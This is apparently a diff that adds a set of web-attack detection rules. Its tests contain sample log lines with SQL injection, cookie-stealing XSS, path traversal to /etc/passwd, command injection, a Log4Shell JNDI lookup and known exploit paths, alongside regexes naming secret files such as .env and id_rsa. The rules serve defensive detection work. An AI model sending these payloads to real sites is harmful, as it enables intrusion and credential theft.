@@ -1,0 +1,420 @@
+title: Attack in a web request
+id: base-web-attack
+name: web_attack
+level: informational
+detection:
+  selection:
+    web.attack.method|exists: true
+  scanner:
+    web.attack.method: scanner-tooling
+  condition: selection and not scanner
+---
+title: Refused or failed web request
+id: base-web-failed
+name: web_failed
+level: informational
+detection:
+  selection:
+    event.category: web
+    event.action: request
+    http.response.status_code: [400, 401, 403, 404, 405, 410, 418, 429]
+  assets:
+    url.path|re: '(?i)\.(?:css|js|map|png|jpe?g|gif|svg|webp|ico|woff2?|ttf)$'
+  condition: selection and not assets
+---
+title: SQL injection
+id: web-sqli
+status: stable
+description: A request contains SQL that would change what the database is asked.
+references: [https://owasp.org/www-community/attacks/SQL_Injection]
+tags: [attack.initial_access, attack.t1190]
+falsepositives: [Forums and tools in which people write about SQL]
+level: medium
+detection:
+  selection: {web.attack.method: [sqli, nosqli]}
+  condition: selection
+tameng:
+  confidence: 0.85
+  entity: [source.ip, url.domain]
+  response:
+    - Look at the status of the answers. A 200 with an unusual size, or a 500, means that the request reached the database.
+    - Use parameters instead of joining SQL and input.
+    - Block the address if it goes on.
+  tests:
+    - {name: union, fires: true, lines: ['203.0.113.9 - - [01/Dec/2026:08:00:00 +0000] "GET /products?id=1%20UNION%20SELECT%20password%20FROM%20users-- HTTP/1.1" 200 512 "-" "Mozilla/5.0"']}
+    - {name: a search with the word select, fires: false, lines: ['203.0.113.9 - - [01/Dec/2026:08:00:00 +0000] "GET /search?q=select+a+shirt+from+the+new+collection HTTP/1.1" 200 512 "-" "Mozilla/5.0"']}
+---
+title: Cross-site scripting
+id: web-xss
+description: A request contains script code that would run in the browser of whoever sees the answer.
+references: [https://owasp.org/www-community/attacks/xss/]
+tags: [attack.initial_access, attack.execution, attack.t1190, attack.t1059.007]
+falsepositives: [Editors that send HTML on purpose]
+level: medium
+detection:
+  selection: {web.attack.method: xss}
+  condition: selection
+tameng:
+  confidence: 0.8
+  entity: [source.ip, url.domain]
+  response: [Check whether the page shows the value without escaping it., Set a Content-Security-Policy., Block the address if it goes on.]
+  tests:
+    - {name: script tag, fires: true, lines: ['203.0.113.9 - - [01/Dec/2026:08:00:00 +0000] "GET /search?q=%3Cscript%3Ealert(document.cookie)%3C/script%3E HTTP/1.1" 200 512 "-" "Mozilla/5.0"']}
+    - {name: a less-than sign, fires: false, lines: ['203.0.113.9 - - [01/Dec/2026:08:00:00 +0000] "GET /search?q=price+%3C+100 HTTP/1.1" 200 512 "-" "Mozilla/5.0"']}
+---
+title: Access to files outside the web directory
+id: web-traversal
+description: A request tries to read a file of the system or a file with secrets.
+tags: [attack.initial_access, attack.credential_access, attack.t1190, attack.t1552.001]
+level: medium
+detection:
+  selection: {web.attack.method: [path-traversal, xxe]}
+  condition: selection
+tameng:
+  confidence: 0.85
+  entity: [source.ip, url.domain]
+  response: [Look at the status and the size of the answers., 'If a file was handed out, change every secret in it.', Block the address if it goes on.]
+  tests:
+    - {name: passwd, fires: true, lines: ['203.0.113.9 - - [01/Dec/2026:08:00:00 +0000] "GET /download?file=../../../../etc/passwd HTTP/1.1" 404 512 "-" "Mozilla/5.0"']}
+    - {name: a usual file, fires: false, lines: ['203.0.113.9 - - [01/Dec/2026:08:00:00 +0000] "GET /download?file=manual.pdf HTTP/1.1" 200 512 "-" "Mozilla/5.0"']}
+---
+title: Attempt to run commands through the web
+id: web-rce
+description: A request contains a command, a template expression, a serialised object or a lookup that would run code on the server.
+tags: [attack.initial_access, attack.execution, attack.t1190, attack.t1059]
+level: high
+detection:
+  selection: {web.attack.method: [cmdi, ssti, jndi, deserialization, prototype-pollution, upload, ssrf]}
+  condition: selection
+tameng:
+  confidence: 0.85
+  entity: [source.ip, url.domain]
+  response: [Look on the server for processes that the web server started in the same minute., Install pending updates of the application and its libraries., Block the address.]
+  tests:
+    - {name: command, fires: true, lines: ['203.0.113.9 - - [01/Dec/2026:08:00:00 +0000] "GET /ping?host=127.0.0.1;cat%20/etc/passwd HTTP/1.1" 200 512 "-" "Mozilla/5.0"']}
+    - {name: log4shell, fires: true, lines: ['203.0.113.9 - - [01/Dec/2026:08:00:00 +0000] "GET /?x=${jndi:ldap://203.0.113.9:1389/a} HTTP/1.1" 200 512 "-" "Mozilla/5.0"']}
+    - {name: a semicolon, fires: false, lines: ['203.0.113.9 - - [01/Dec/2026:08:00:00 +0000] "GET /products;view=list?page=2 HTTP/1.1" 200 512 "-" "Mozilla/5.0"']}
+---
+title: Exploit for a known vulnerability
+id: web-known-exploit
+description: A request has the shape of a published exploit for one certain product.
+tags: [attack.initial_access, attack.t1190]
+falsepositives: [Your own vulnerability scanner]
+level: high
+detection:
+  selection: {web.attack.method: nday}
+  condition: selection
+tameng:
+  confidence: 0.85
+  entity: [source.ip, web.attack.rule]
+  response: [Check whether you run this product. If not nothing can have happened., 'If you do, install the update and look for traces on the server.', Block the address.]
+  tests:
+    - {name: a known path, fires: true, lines: ['203.0.113.9 - - [01/Dec/2026:08:00:00 +0000] "GET /cgi-bin/.%2e/.%2e/.%2e/.%2e/bin/sh HTTP/1.1" 404 512 "-" "Mozilla/5.0"', '203.0.113.9 - - [01/Dec/2026:08:00:00 +0000] "GET /vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php HTTP/1.1" 404 512 "-" "Mozilla/5.0"', '203.0.113.9 - - [01/Dec/2026:08:00:00 +0000] "GET /index.php?s=/index/\\think\\app/invokefunction&function=call_user_func_array&vars[0]=phpinfo HTTP/1.1" 404 512 "-" "Mozilla/5.0"']}
+    - {name: front page, fires: false, lines: ['203.0.113.9 - - [01/Dec/2026:08:00:00 +0000] "GET / HTTP/1.1" 200 512 "-" "Mozilla/5.0"']}
+---
+title: Manipulated web request
+id: web-manipulated
+description: 'A request is built to be misread, for example with line breaks for headers, a foreign redirect target or a path that is encoded several times.'
+tags: [attack.initial_access, attack.stealth, attack.t1190, attack.t1027]
+level: low
+detection:
+  selection: {web.attack.method: [crlf, hpp, open-redirect, evasion, path-variant, smuggling, cache-poison, mass-assignment, price-tamper, param-mining, spec-probe, secret-file-probe, prompt-injection]}
+  condition: selection
+tameng:
+  confidence: 0.6
+  entity: [source.ip, url.domain]
+  response: [Look at the other requests of the address.]
+  tests:
+    - {name: header injection, fires: true, lines: ['203.0.113.9 - - [01/Dec/2026:08:00:00 +0000] "GET /go?to=%0d%0aSet-Cookie:%20a=b HTTP/1.1" 200 512 "-" "Mozilla/5.0"']}
+    - {name: usual, fires: false, lines: ['203.0.113.9 - - [01/Dec/2026:08:00:00 +0000] "GET /go?to=/cart HTTP/1.1" 200 512 "-" "Mozilla/5.0"']}
+---
+title: Attack was answered with success
+id: web-attack-answered
+description: Requests with an attack were answered with a page instead of a refusal, and one of them more than once. That does not prove a break-in, but it says where to look first.
+tags: [attack.initial_access, attack.t1190]
+falsepositives: [Applications that answer everything with 200]
+level: high
+correlation:
+  type: event_count
+  rules: web_attack_ok
+  group-by: [source.ip, url.path]
+  timespan: 10m
+  condition: {gte: 5}
+tameng:
+  confidence: 0.55
+  response: [Repeat one of the requests in a test environment and look at the answer., Look at the logs of the application and the database for the same time., Fix the parameter.]
+  tests:
+    - name: six times 200
+      fires: true
+      repeat: 6
+      lines: ['203.0.113.9 - - [01/Dec/2026:08:00:00 +0000] "GET /products?id={n}%20UNION%20SELECT%20password%20FROM%20users-- HTTP/1.1" 200 512 "-" "Mozilla/5.0"']
+    - name: refused
+      fires: false
+      repeat: 6
+      lines: ['203.0.113.9 - - [01/Dec/2026:08:00:00 +0000] "GET /products?id={n}%20UNION%20SELECT%20password%20FROM%20users-- HTTP/1.1" 403 512 "-" "Mozilla/5.0"']
+---
+title: Attack in a request that was answered normally
+id: base-web-attack-ok
+name: web_attack_ok
+level: informational
+detection:
+  selection:
+    web.attack.method|exists: true
+    http.response.status_code|lt: 400
+  scanner:
+    web.attack.method: scanner-tooling
+  condition: selection and not scanner
+---
+title: Known attack tool
+id: web-scanner
+description: A program for finding or using holes says its name in the request.
+tags: [attack.reconnaissance, attack.t1595.002]
+falsepositives: [Your own security tests]
+level: low
+detection:
+  selection: {web.attack.method: scanner-tooling}
+  condition: selection
+tameng:
+  confidence: 0.9
+  entity: [source.ip]
+  response: ['If the test is yours, write an exception with an end date.', Otherwise block the address.]
+  tests:
+    - {name: sqlmap, fires: true, lines: ['203.0.113.9 - - [01/Dec/2026:08:00:00 +0000] "GET / HTTP/1.1" 200 512 "-" "sqlmap/1.8#stable (https://sqlmap.org)"']}
+    - {name: browser, fires: false, lines: ['203.0.113.9 - - [01/Dec/2026:08:00:00 +0000] "GET / HTTP/1.1" 200 512 "-" "Mozilla/5.0 (X11; Linux x86_64; rv:128.0) Gecko/20100101 Firefox/128.0"']}
+---
+title: Search for hidden files and directories
+id: web-enumeration
+description: One address asked for many different paths that do not exist or are not allowed.
+tags: [attack.reconnaissance, attack.discovery, attack.t1595.003, attack.t1083]
+falsepositives: [A search engine after a site has moved, A broken link checker]
+level: medium
+correlation:
+  type: value_count
+  rules: web_failed
+  group-by: [source.ip]
+  timespan: 5m
+  condition: {field: url.path, gte: 40}
+  generate: true
+tameng:
+  confidence: 0.85
+  response: [See which of the requests were answered with 200., Block the address for a limited time.]
+  tests:
+    - name: fifty paths
+      fires: true
+      repeat: 50
+      lines: ['203.0.113.9 - - [01/Dec/2026:08:00:00 +0000] "GET /backup{n}.zip HTTP/1.1" 404 153 "-" "Mozilla/5.0"']
+    - name: one broken picture
+      fires: false
+      repeat: 50
+      lines: ['203.0.113.9 - - [01/Dec/2026:08:00:00 +0000] "GET /missing HTTP/1.1" 404 153 "-" "Mozilla/5.0"']
+---
+title: Request for files that must not be public
+id: base-web-secret-path
+name: web_secret_path
+level: informational
+detection:
+  selection:
+    event.category: web
+    url.path|re: '(?i)(?:^|/)(?:\.env(?:\.\w+)?|\.git/(?:config|HEAD)|\.svn/entries|\.aws/credentials|\.ssh/|wp-config\.php[.~\w]*|id_rsa|phpinfo\.php|server-status|actuator/(?:env|heapdump|gateway)|\.DS_Store|[^/]*\.(?:sql|bak|pem|key|p12|kdbx)|(?:backup|dump|db)\.(?:zip|tar\.gz|tgz|sql)|adminer(?:-[\d.]+)?\.php|vendor/phpunit/)'
+  condition: selection
+---
+title: File with secrets was handed out
+id: web-secret-served
+description: A file that usually contains passwords, keys or source code was requested and answered with success.
+tags: [attack.initial_access, attack.credential_access, attack.t1552.001, attack.t1190]
+falsepositives: [An application that answers every address with 200]
+level: high
+detection:
+  path:
+    url.path|re: '(?i)(?:^|/)(?:\.env(?:\.\w+)?|\.git/(?:config|HEAD)|\.svn/entries|\.aws/credentials|wp-config\.php[.~\w]+|id_rsa|actuator/(?:env|heapdump)|[^/]*\.(?:sql|kdbx|p12)|(?:backup|dump|db)\.(?:zip|tar\.gz|tgz|sql))$'
+  ok:
+    http.request.method: GET
+    http.response.status_code: [200, 206]
+  condition: path and ok
+tameng:
+  confidence: 0.65
+  entity: [url.domain, url.path]
+  response: [Open the address yourself and see what it returns., 'If it is real, remove the file and change every secret in it.', Forbid such names in the web server.]
+  tests:
+    - {name: env file, fires: true, lines: ['203.0.113.9 - - [01/Dec/2026:08:00:00 +0000] "GET /.env HTTP/1.1" 200 512 "-" "Mozilla/5.0"']}
+    - {name: not there, fires: false, lines: ['203.0.113.9 - - [01/Dec/2026:08:00:00 +0000] "GET /.env HTTP/1.1" 404 153 "-" "Mozilla/5.0"']}
+---
+title: Search for files with secrets
+id: web-secret-search
+description: One address asked for several files that usually contain secrets.
+tags: [attack.reconnaissance, attack.t1595.003]
+level: medium
+correlation:
+  type: value_count
+  rules: web_secret_path
+  group-by: [source.ip]
+  timespan: 10m
+  condition: {field: url.path, gte: 4}
+tameng:
+  confidence: 0.85
+  response: [See whether one of the files was handed out., Block the address.]
+  tests:
+    - name: the usual list
+      fires: true
+      lines:
+        - '203.0.113.9 - - [01/Dec/2026:08:00:00 +0000] "GET /.env HTTP/1.1" 404 153 "-" "Mozilla/5.0"'
+        - '203.0.113.9 - - [01/Dec/2026:08:00:00 +0000] "GET /.git/config HTTP/1.1" 404 153 "-" "Mozilla/5.0"'
+        - '203.0.113.9 - - [01/Dec/2026:08:00:00 +0000] "GET /wp-config.php.bak HTTP/1.1" 404 153 "-" "Mozilla/5.0"'
+        - '203.0.113.9 - - [01/Dec/2026:08:00:00 +0000] "GET /backup.zip HTTP/1.1" 404 153 "-" "Mozilla/5.0"'
+    - name: once
+      fires: false
+      repeat: 5
+      lines: ['203.0.113.9 - - [01/Dec/2026:08:00:00 +0000] "GET /.env HTTP/1.1" 404 153 "-" "Mozilla/5.0"']
+---
+title: Failed login on a website
+id: base-web-login-failed
+name: web_login_failed
+level: informational
+detection:
+  path:
+    event.category: web
+    http.request.method: POST
+    url.path|re: '(?i)(?:^|/)(?:log-?in|sign-?in|auth(?:enticate)?|sessions?|oauth/token|token|wp-login\.php|xmlrpc\.php|j_security_check)(?:/|$|\.\w+$)'
+  failed:
+    http.response.status_code: [400, 401, 403, 422, 429]
+  condition: path and failed
+---
+title: Login attempts on a website
+id: web-login-brute-force
+description: One address failed to log in to a website again and again. An access log shows neither the names nor the passwords, so this may be guessing on one account or stolen lists for many.
+tags: [attack.credential_access, attack.t1110, attack.t1110.004]
+falsepositives: [Many people behind one address after a change of the login]
+level: medium
+correlation:
+  type: event_count
+  rules: web_login_failed
+  group-by: [source.ip]
+  timespan: 5m
+  condition: {gte: 20}
+  generate: true
+tameng:
+  confidence: 0.8
+  response: [Limit attempts for each account and address., Require a second factor., Block the address for a limited time.]
+  tests:
+    - name: thirty in a minute
+      fires: true
+      repeat: 30
+      every: 2s
+      lines: ['203.0.113.9 - - [01/Dec/2026:08:00:00 +0000] "POST /api/v1/login HTTP/1.1" 401 64 "-" "python-requests/2.32"']
+    - name: three
+      fires: false
+      repeat: 3
+      every: 2s
+      lines: ['203.0.113.9 - - [01/Dec/2026:08:00:00 +0000] "POST /api/v1/login HTTP/1.1" 401 64 "-" "Mozilla/5.0"']
+---
+title: Login on a website succeeded after many failures
+id: web-login-guessed
+description: After many failed attempts the login was answered with success.
+tags: [attack.credential_access, attack.initial_access, attack.t1110, attack.t1078]
+falsepositives: [Many people behind one address]
+level: high
+correlation:
+  type: temporal_ordered
+  rules: [web-login-brute-force, web_login_ok]
+  group-by: [source.ip]
+  timespan: 30m
+  generate: true
+tameng:
+  confidence: 0.65
+  response: [Find the account in the log of the application., End its sessions and ask for a new password., Block the address.]
+  tests:
+    - name: success at the end
+      fires: true
+      every: 2s
+      lines:
+        - '@25 203.0.113.9 - - [01/Dec/2026:08:00:00 +0000] "POST /api/v1/login HTTP/1.1" 401 64 "-" "python-requests/2.32"'
+        - '203.0.113.9 - - [01/Dec/2026:08:00:00 +0000] "POST /api/v1/login HTTP/1.1" 200 640 "-" "python-requests/2.32"'
+    - name: never
+      fires: false
+      every: 2s
+      lines: ['@25 203.0.113.9 - - [01/Dec/2026:08:00:00 +0000] "POST /api/v1/login HTTP/1.1" 401 64 "-" "python-requests/2.32"']
+---
+title: Successful login on a website
+id: base-web-login-ok
+name: web_login_ok
+level: informational
+detection:
+  path:
+    event.category: web
+    http.request.method: POST
+    url.path|re: '(?i)(?:^|/)(?:log-?in|sign-?in|auth(?:enticate)?|sessions?|oauth/token|token|wp-login\.php|j_security_check)(?:/|$|\.\w+$)'
+  ok:
+    http.response.status_code: [200, 201, 204, 302, 303]
+  condition: path and ok
+---
+title: Request to an API
+id: base-api-request
+name: api_request
+level: informational
+detection:
+  selection:
+    event.category: web
+    url.path|re: '(?i)^/(?:api|v\d+|graphql|rest)(?:/|$)'
+  condition: selection
+---
+title: Objects are read one after the other
+id: web-object-enumeration
+description: One address asked an API for very many different objects within a few minutes, as somebody does who counts through identifiers.
+tags: [attack.collection, attack.discovery, attack.t1530, attack.t1087]
+falsepositives: [Partners that synchronise their data, Search engines]
+level: medium
+correlation:
+  type: value_count
+  rules: api_request
+  group-by: [source.ip]
+  timespan: 5m
+  condition: {field: url.path, gte: 300}
+tameng:
+  confidence: 0.5
+  response: [Check whether the API returns objects of other people., Limit the number of requests., Ask the partner if the address is known.]
+  tests:
+    - name: four hundred orders
+      fires: true
+      repeat: 400
+      every: 100ms
+      lines: ['203.0.113.9 - - [01/Dec/2026:08:00:00 +0000] "GET /api/v1/orders/{n} HTTP/1.1" 200 640 "-" "python-requests/2.32"']
+    - name: one object
+      fires: false
+      repeat: 400
+      every: 100ms
+      lines: ['203.0.113.9 - - [01/Dec/2026:08:00:00 +0000] "GET /api/v1/status HTTP/1.1" 200 640 "-" "Mozilla/5.0"']
+---
+title: Unusual number of requests
+id: web-volume
+description: A website received far more requests than is usual at this time of day.
+tags: [attack.impact, attack.t1498, attack.t1499]
+falsepositives: [A campaign or an article that brings many visitors]
+level: medium
+baseline:
+  type: volume
+  rules: base-web-request
+  group-by: [url.domain]
+  bucket: 5m
+  learn: 3d
+  factor: 6
+  minimum: 500
+tameng:
+  confidence: 0.4
+  response: ['See where the requests come from (Network monitoring, top addresses).', 'If they come from few addresses, limit or block them.', 'If they come from everywhere, use the protection of your provider.']
+  tests:
+    - name: far more than usual
+      fires: true
+      events:
+        - {'@repeat': '1000', '@every': 5m, event.category: web, event.action: request, url.domain: shop.example.com}
+        - {'@repeat': '700', '@every': 100ms, event.category: web, event.action: request, url.domain: shop.example.com}
+    - name: learning
+      fires: false
+      repeat: 100
+      events: [{event.category: web, event.action: request, url.domain: shop.example.com}]
+---
+title: Web request
+id: base-web-request
+level: informational
+detection:
+  selection: {event.category: web, event.action: request}
+  condition: selection
